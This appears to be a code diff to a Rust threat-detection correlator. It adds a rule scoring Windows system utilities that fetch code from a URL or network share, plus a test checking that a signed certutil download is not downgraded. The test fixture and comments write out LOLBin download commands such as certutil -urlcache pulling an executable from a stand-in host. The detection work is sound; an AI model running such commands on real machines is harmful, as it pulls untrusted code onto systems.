@@ -378,6 +378,14 @@ pub fn correlate(
         let has_sec_disabled = any_cmd(&pt.security_disabling);
         let is_lolbin = pr.lolbins.contains(&name_lower);
         let has_proxy_exec = is_lolbin && any_cmd(&pt.proxy_exec_target);
+        // Системная утилита тянет код из интернета или с сетевой шары
+        // (certutil -urlcache http://…, regsvr32 /i:http://…): подпись
+        // Microsoft здесь ничего не оправдывает
+        let has_lolbin_remote = any_cmd(&pt.lolbin_remote);
+        if has_lolbin_remote {
+            score += 4;
+            reasons.push("System utility fetches code from a URL or network share".to_string());
+        }
         let has_new_task = tasks.iter().any(|t| contains_ci(&t.actions, &name));
         let has_susp_service = susp_services
             .iter()
@@ -418,6 +426,7 @@ pub fn correlate(
         // Индикаторы самого процесса (не стиля командной строки): их не
         // гасит и доверенный запускающий инструмент
         let has_strong_artifact = is_known_bad
+            || has_lolbin_remote
             || is_masquerade
             || is_tunnel_tool
             || has_cred_access
@@ -742,6 +751,25 @@ mod tests {
             .unwrap();
         assert_eq!(ps.severity, Severity::Alert);
         assert!(ps.mitre.contains(&"T1059.001".to_string()));
+    }
+
+    #[test]
+    fn signed_lolbin_fetching_url_is_not_downgraded() {
+        let exe = r"C:\Windows\System32\certutil.exe";
+        let s = snap(vec![proc(
+            30,
+            4,
+            "certutil.exe",
+            exe,
+            r"certutil.exe -urlcache -split -f http://x.test/p.exe C:\Users\Public\p.exe",
+        )]);
+        let f = correlate(&s, &Rules::builtin(), &files(&[exe]));
+        let c = f
+            .iter()
+            .find(|f| f.message.starts_with("certutil.exe"))
+            .expect("certutil finding");
+        assert_ne!(c.severity, Severity::Info, "{}", c.message);
+        assert!(!c.message.contains("→INFO"));
     }
 
     #[test]
